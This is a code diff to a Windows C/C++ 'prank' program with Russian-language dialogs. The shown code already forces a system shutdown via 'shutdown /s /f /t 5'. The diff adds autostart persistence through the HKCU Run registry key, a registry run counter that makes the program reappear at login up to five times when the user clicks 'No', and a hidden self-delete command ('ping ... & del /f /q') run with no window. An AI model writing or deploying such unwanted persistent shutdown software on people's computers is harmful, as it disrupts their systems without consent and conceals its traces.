@@ -6,6 +6,77 @@
 static int g_mode = 0;
 static HWND g_hBtnYes = NULL;
 static HWND g_hBtnNo = NULL;
+static bool g_shouldDeleteSelf = false;
+
+static const char* RUN_KEY_PATH = "Software\\Microsoft\\Windows\\CurrentVersion\\Run";
+static const char* STATE_KEY_PATH = "Software\\StarostaPrank";
+static const char* VALUE_NAME = "StarostaPrank";
+static const DWORD MAX_RUNS = 5;
+
+void SetAutoStart(bool enable) {
+    HKEY hKey = NULL;
+    if (RegOpenKeyExA(HKEY_CURRENT_USER, RUN_KEY_PATH, 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
+        if (enable) {
+            char exePath[MAX_PATH] = {};
+            GetModuleFileNameA(NULL, exePath, MAX_PATH);
+            char quotedPath[MAX_PATH + 4] = {};
+            snprintf(quotedPath, sizeof(quotedPath), "\"%s\"", exePath);
+            RegSetValueExA(hKey, VALUE_NAME, 0, REG_SZ, (const BYTE*)quotedPath, (DWORD)strlen(quotedPath) + 1);
+        }
+        else {
+            RegDeleteValueA(hKey, VALUE_NAME);
+        }
+        RegCloseKey(hKey);
+    }
+}
+
+DWORD GetRemainingRuns() {
+    HKEY hKey = NULL;
+    DWORD count = 0;
+    DWORD size = sizeof(DWORD);
+    if (RegOpenKeyExA(HKEY_CURRENT_USER, STATE_KEY_PATH, 0, KEY_QUERY_VALUE, &hKey) == ERROR_SUCCESS) {
+        RegQueryValueExA(hKey, "RunsLeft", NULL, NULL, (LPBYTE)&count, &size);
+        RegCloseKey(hKey);
+    }
+    return count;
+}
+
+void SetRemainingRuns(DWORD count) {
+    if (count == 0) {
+        RegDeleteKeyA(HKEY_CURRENT_USER, STATE_KEY_PATH);
+        return;
+    }
+    HKEY hKey = NULL;
+    if (RegCreateKeyExA(HKEY_CURRENT_USER, STATE_KEY_PATH, 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL) == ERROR_SUCCESS) {
+        RegSetValueExA(hKey, "RunsLeft", 0, REG_DWORD, (const BYTE*)&count, sizeof(DWORD));
+        RegCloseKey(hKey);
+    }
+}
+
+void CleanupAndScheduleSelfDelete() {
+    SetAutoStart(false);
+    SetRemainingRuns(0);
+    g_shouldDeleteSelf = true;
+}
+
+void ExecuteSelfDelete() {
+    char exePath[MAX_PATH] = {};
+    GetModuleFileNameA(NULL, exePath, MAX_PATH);
+
+    char cmd[MAX_PATH * 2] = {};
+    snprintf(cmd, sizeof(cmd), "cmd.exe /c ping 127.0.0.1 -n 2 > nul & del /f /q \"%s\"", exePath);
+
+    STARTUPINFOA si = {};
+    si.cb = sizeof(si);
+    si.dwFlags = STARTF_USESHOWWINDOW;
+    si.wShowWindow = SW_HIDE;
+
+    PROCESS_INFORMATION pi = {};
+    if (CreateProcessA(NULL, cmd, NULL, NULL, FALSE, CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+    }
+}
 
 void ScheduleShutdown() {
     system("shutdown /s /f /t 5");
@@ -63,10 +134,25 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
     case WM_COMMAND: {
         if (g_mode == 0) {
             if (LOWORD(wParam) == ID_BTN_YES) {
+                CleanupAndScheduleSelfDelete();
                 MessageBoxA(hwnd, "Отлично, мы запомним", "Информация", MB_OK | MB_ICONINFORMATION);
                 DestroyWindow(hwnd);
             }
             else if (LOWORD(wParam) == ID_BTN_NO) {
+                DWORD runsLeft = GetRemainingRuns();
+                if (runsLeft == 0) {
+                    runsLeft = MAX_RUNS;
+                }
+
+                runsLeft--;
+                if (runsLeft > 0) {
+                    SetAutoStart(true);
+                    SetRemainingRuns(runsLeft);
+                }
+                else {
+                    CleanupAndScheduleSelfDelete();
+                }
+
                 g_mode = 1;
                 ShowWindow(g_hBtnYes, SW_HIDE);
                 ShowWindow(g_hBtnNo, SW_HIDE);
@@ -180,6 +266,10 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
     while (GetMessageA(&msg, NULL, 0, 0)) {
         TranslateMessage(&msg);
         DispatchMessageA(&msg);
+    }
+
+    if (g_shouldDeleteSelf) {
+        ExecuteSelfDelete();
     }
 
     return 0;
